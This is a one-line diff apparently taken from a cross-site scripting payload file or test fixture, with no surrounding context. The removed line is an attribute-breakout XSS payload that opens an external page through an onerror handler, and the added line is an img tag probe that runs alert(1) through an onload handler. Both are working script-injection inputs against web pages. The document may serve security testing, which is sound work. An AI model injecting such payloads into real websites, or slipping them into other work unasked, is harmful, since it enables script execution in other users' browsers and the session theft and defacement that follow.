@@ -1,1 +1,1 @@
-"><img src=x onerror=window.open('https://www.google.com/');>
+<img src=x onload=alert(1); />
